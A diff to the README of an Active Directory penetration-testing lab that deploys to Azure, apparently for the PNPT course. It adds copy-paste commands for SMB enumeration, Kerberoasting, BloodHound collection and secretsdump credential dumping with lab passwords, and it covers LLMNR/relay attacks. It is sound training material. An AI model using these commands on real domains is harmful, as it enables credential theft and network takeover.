@@ -98,3 +98,41 @@ Everything lives in [`ansible/group_vars/all.yml`](../ansible/group_vars/all.yml
 - `disable_defender` / `disable_firewall` / `disable_llmnr` toggles
 
 Change it once; both Vagrant and Terraform paths pick it up.
+
+---
+
+## One-button Azure deploy (recommended)
+
+The fastest path. From your Kali:
+```bash
+az login
+./deploy-azure.sh
+```
+On first run it auto-creates `terraform/terraform.tfvars` (detects your public IP, prompts for a
+VM admin password). On later runs it refreshes your IP automatically if it changed. When it finishes
+it prints `ATTACK_FROM_KALI.txt` with the public IPs and copy-paste attack commands.
+
+Teardown: `./destroy-azure.sh`
+
+## Attacking from your home Kali
+
+The NSG allows your IP to the AD attack ports (88/135/139/389/445/636/3268/5985-5986/3389 + the RPC
+dynamic range), so these work straight from home:
+```bash
+# add the DC to /etc/hosts first (ATTACK_FROM_KALI.txt gives the exact line)
+nxc smb <dc-ip> -u fcastle -p Password1 -d MARVEL.local
+impacket-GetUserSPNs -request -dc-ip <dc-ip> MARVEL.local/fcastle:Password1
+bloodhound-python -u fcastle -p Password1 -d MARVEL.local -ns <dc-ip> -c All --zip
+impacket-secretsdump MARVEL.local/SQL_Service:'<cracked-pw>'@<dc-ip>
+```
+
+### Broadcast attacks (LLMNR / relay / mitm6)
+
+These need to be on the same layer-2 segment as the victims, so they won't work from home over the
+internet. Two options:
+1. **Deploy a Kali in Azure** on the same subnet — add a small Linux VM to `vms.tf` in `snet-adlab`,
+   then SSH/RDP to it and run Responder/ntlmrelayx there.
+2. **Point-to-site VPN** into the VNet so your home Kali joins `10.0.2.0/24` virtually.
+
+For the PEH/PNPT path you've already done LLMNR + relay locally, so routed access from home covers
+the rest of the course (enum → Kerberoast → DCSync → post-ex).
